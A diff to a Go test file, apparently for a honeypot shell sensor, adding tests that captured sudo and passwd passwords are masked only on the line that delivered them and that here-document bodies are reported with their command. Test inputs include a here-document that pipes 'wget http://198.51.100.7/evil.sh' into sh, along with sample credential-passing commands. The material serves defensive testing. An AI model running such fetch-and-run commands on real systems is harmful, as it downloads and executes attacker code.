@@ -4,6 +4,7 @@
 package sensors
 
 import (
+	"context"
 	"fmt"
 	"io"
 	"log"
@@ -117,10 +118,11 @@ func TestShellExecScriptIsBounded(t *testing.T) {
 	}
 }
 
-// Every password the shell captures is masked in every command the session
-// reports after it, and in its own line, whatever brought it; the agent's
-// log never holds it. Other text stays as typed.
-func TestShellCapturedPasswordsAreMaskedEverywhere(t *testing.T) {
+// A password the command line delivers (a here-string, a here-document, a
+// pipeline) is masked in that line, and the line's events say masked:
+// true; it is in one sudo_password event's password field and nowhere else,
+// the log included.
+func TestShellCapturedPasswordsAreMaskedOnTheirLine(t *testing.T) {
 	shortDelays(t, 0, 0, 30*time.Second)
 	logged := &lockedLog{}
 	prev := log.Writer()
@@ -142,16 +144,16 @@ func TestShellCapturedPasswordsAreMaskedEverywhere(t *testing.T) {
 		}
 		_, _ = session.CombinedOutput(script)
 	}
-	cases := []struct{ user, script, pw string }{
-		{"alice", "sudo -S id <<< Hs1-herestr", "Hs1-herestr"},
-		{"alice", "cat <<< Hs2-catpipe | sudo -S id", "Hs2-catpipe"},
-		{"alice", "echo Hs3-teepipe | tee /dev/null | sudo -S id", "Hs3-teepipe"},
-		{"alice", `echo -e 'Hs4-passwd\nHs4-passwd' | passwd`, "Hs4-passwd"},
-		{"root", "echo root:Hs5-chpass | sudo chpasswd", "Hs5-chpass"},
-		{"root", `echo -e 'Hs6-rootpw\nHs6-rootpw' | passwd`, "Hs6-rootpw"},
-		{"alice", "sudo -S id <<EOF\nHs7-heredoc\nEOF\necho Hs7-heredoc", "Hs7-heredoc"},
-		{"alice", "P=Hs8-earlier; echo $P | sudo -S id", "Hs8-earlier"},
-		{"alice", "printf '%s\\n' Hs9-printf | sudo -S -k id; echo again Hs9-printf", "Hs9-printf"},
+	cases := []struct{ user, script, pw, shown string }{
+		{"alice", "sudo -S id <<< Hs1-herestr", "Hs1-herestr", "sudo -S id <<< ********"},
+		{"alice", "cat <<< Hs2-catpipe | sudo -S id", "Hs2-catpipe", "cat <<< ******** | sudo -S id"},
+		{"alice", "echo Hs3-teepipe | tee /dev/null | sudo -S id", "Hs3-teepipe", "echo ******** | tee /dev/null | sudo -S id"},
+		{"alice", `echo -e 'Hs4-passwd\nHs4-passwd' | passwd`, "Hs4-passwd", `echo -e '********\n********' | passwd`},
+		{"root", "echo root:Hs5-chpass | sudo chpasswd", "Hs5-chpass", "echo root:******** | sudo chpasswd"},
+		{"root", `echo -e 'Hs6-rootpw\nHs6-rootpw' | passwd`, "Hs6-rootpw", `echo -e '********\n********' | passwd`},
+		{"alice", "sudo -S id <<EOF\nHs7-heredoc\nEOF", "Hs7-heredoc", "sudo -S id <<EOF?********?EOF"},
+		{"alice", "P=Hs8-earlier; echo $P | sudo -S id", "Hs8-earlier", "P=********"},
+		{"alice", "printf '%s\\n' Hs9-printf | sudo -S -k id; echo again Hs9-printf", "Hs9-printf", "printf '%s\\n' ******** | sudo -S -k id"},
 	}
 	for _, c := range cases {
 		run(c.user, c.script)
@@ -160,7 +162,7 @@ func TestShellCapturedPasswordsAreMaskedEverywhere(t *testing.T) {
 	time.Sleep(100 * time.Millisecond)
 	all := triggers.all()
 	for _, c := range cases {
-		inPassword, elsewhere := 0, 0
+		inPassword, elsewhere, shown := 0, 0, false
 		for _, tr := range all {
 			for k, v := range tr.Detail {
 				n := strings.Count(fmt.Sprint(v), c.pw)
@@ -170,22 +172,90 @@ func TestShellCapturedPasswordsAreMaskedEverywhere(t *testing.T) {
 					elsewhere += n
 				}
 			}
+			if tr.Detail["command"] == c.shown {
+				shown = true
+				if tr.Detail["masked"] != true {
+					t.Errorf("%s: %q is not marked masked", c.script, c.shown)
+				}
+			}
 		}
 		if inPassword != 1 || elsewhere != 0 {
 			t.Errorf("%s: the password is in %d password fields and %d other places", c.script, inPassword, elsewhere)
+		}
+		if !shown {
+			t.Errorf("%s: no command reported as %q", c.script, c.shown)
 		}
 		if strings.Contains(logged.String(), c.pw) {
 			t.Errorf("%s: the log holds the password", c.script)
 		}
 	}
-	var shown []string
+	var evidence []string
 	for _, tr := range all {
 		if cmd, _ := tr.Detail["command"].(string); strings.Contains(cmd, "Evidence") {
-			shown = append(shown, cmd)
+			evidence = append(evidence, cmd)
+			if tr.Detail["masked"] != nil {
+				t.Errorf("%q is marked masked", cmd)
+			}
 		}
 	}
-	if strings.Join(shown, "|") != "mysql -pEvidence1 db|sshpass -p Evidence2 ssh h" {
-		t.Errorf("other text was changed: %q", shown)
+	if strings.Join(evidence, "|") != "mysql -pEvidence1 db|sshpass -p Evidence2 ssh h" {
+		t.Errorf("other text was changed: %q", evidence)
+	}
+}
+
+// Masking cannot erase evidence: a password masks only the line that
+// delivered it, not a later one that holds the same text; one typed at a
+// prompt masks nothing; past the ninth, a password is not reported and
+// its line is not masked.
+func TestShellMaskingKeepsTheEvidence(t *testing.T) {
+	shortDelays(t, 0, 0, 30*time.Second)
+	commands := func(events []shellEvent) (out []string) {
+		for _, e := range events {
+			if e.Event == "command" {
+				out = append(out, fmt.Sprint(e.Detail["command"]))
+			}
+		}
+		return out
+	}
+	// The password "echo", delivered by a line, then echo used again.
+	_, _, _, events := runSplit(testShellEnv(t, "alice"), "sudo -S id <<< echo\necho hello", "")
+	if got := commands(events); strings.Join(got, "|") != "sudo -S id <<< ********|echo hello" {
+		t.Errorf("commands %q", got)
+	}
+	for _, e := range events {
+		if e.Detail["command"] == "echo hello" && e.Detail["masked"] != nil {
+			t.Errorf("the later line is marked masked: %+v", e.Detail)
+		}
+	}
+	// Typed at sudo's prompt: on no line, nothing masked.
+	env := testShellEnv(t, "alice")
+	env.PTY = true
+	events = nil
+	runShellIO(env, "", strings.NewReader("sudo -l\recho\r\x03echo hello\rexit\r"), io.Discard, func(e shellEvent) { events = append(events, e) })
+	if got := commands(events); strings.Join(got, "|") != "sudo -l|echo hello|exit" {
+		t.Errorf("after a typed password: %q", got)
+	}
+	for _, e := range events {
+		if e.Detail["masked"] != nil {
+			t.Errorf("masked after a typed password: %+v", e.Detail)
+		}
+	}
+	// Ten passwords piped: nine reported and masked; the tenth is neither.
+	// The operator sees its line as typed, and no sudo_password for it.
+	var script []string
+	for i := 1; i <= 10; i++ {
+		script = append(script, fmt.Sprintf("echo Pw%02d-tenth | sudo -S -k id", i))
+	}
+	_, _, _, events = runSplit(testShellEnv(t, "alice"), strings.Join(script, "\n"), "")
+	var reported []string
+	for _, e := range events {
+		if e.Event == "sudo_password" {
+			reported = append(reported, fmt.Sprint(e.Detail["password"]))
+		}
+	}
+	got := commands(events)
+	if len(reported) != 9 || reported[8] != "Pw09-tenth" || len(got) != 10 || got[8] != "echo ******** | sudo -S -k id" || got[9] != "echo Pw10-tenth | sudo -S -k id" {
+		t.Errorf("passwords %q, commands %q", reported, got)
 	}
 }
 
@@ -210,6 +280,61 @@ func TestShellHereDocuments(t *testing.T) {
 		if e.Detail["command"] == "body" || e.Detail["command"] == "EOF" {
 			t.Errorf("a body line was reported as a command: %+v", e)
 		}
+	}
+	// The body is reported with its command, at a prompt and in an exec,
+	// when it ends, at the bound, at Ctrl-C and when the client goes.
+	reported := func(input string, pty bool) []string {
+		env := testShellEnv(t, "alice")
+		env.PTY = pty
+		var got []string
+		script, in := "", strings.NewReader(input)
+		if !pty {
+			script, in = input, strings.NewReader("")
+		}
+		runShellIO(env, script, in, io.Discard, func(e shellEvent) {
+			if e.Event == "command" {
+				got = append(got, fmt.Sprint(e.Detail["command"]))
+			}
+		})
+		return got
+	}
+	fetch := "sh <<EOF?wget http://198.51.100.7/evil.sh?EOF"
+	for _, c := range []struct {
+		input string
+		pty   bool
+		want  []string
+	}{
+		{"sh <<EOF\rwget http://198.51.100.7/evil.sh\rEOF\rexit\r", true, []string{fetch, "exit"}},
+		{"sh <<EOF\nwget http://198.51.100.7/evil.sh\nEOF\nid", false, []string{fetch, "id"}},
+		{"sh <<EOF\rwget http://198.51.100.7/evil.sh\r\x03id\rexit\r", true, []string{"sh <<EOF?wget http://198.51.100.7/evil.sh?EOF", "id", "exit"}},
+		{"sh <<EOF\rwget http://198.51.100.7/evil.sh\r", true, []string{fetch}}, // the input ends
+		{"cat <<EOF\r" + strings.Repeat("x\r", 64) + "id\rexit\r", true, []string{"cat <<EOF?" + strings.Repeat("x?", 64) + "EOF", "id", "exit"}},
+	} {
+		if got := reported(c.input, c.pty); fmt.Sprintf("%q", got) != fmt.Sprintf("%q", c.want) {
+			t.Errorf("%q:\n got %q\nwant %q", c.input, got, c.want)
+		}
+	}
+	// The client goes away in the middle of a body: the line is reported.
+	ctx, cancel := context.WithCancel(context.Background())
+	env = testShellEnv(t, "alice")
+	env.PTY, env.Ctx = true, ctx
+	pr, pw := io.Pipe()
+	done := make(chan []string)
+	go func() {
+		var got []string
+		runShellIO(env, "", pr, io.Discard, func(e shellEvent) {
+			if e.Event == "command" {
+				got = append(got, fmt.Sprint(e.Detail["command"]))
+			}
+		})
+		done <- got
+	}()
+	_, _ = pw.Write([]byte("sh <<EOF\rwget http://198.51.100.7/evil.sh\r"))
+	time.Sleep(50 * time.Millisecond)
+	cancel()
+	_ = pw.CloseWithError(io.ErrClosedPipe)
+	if got := <-done; fmt.Sprintf("%q", got) != fmt.Sprintf("%q", []string{fetch}) {
+		t.Errorf("after the client went: %q", got)
 	}
 }
 
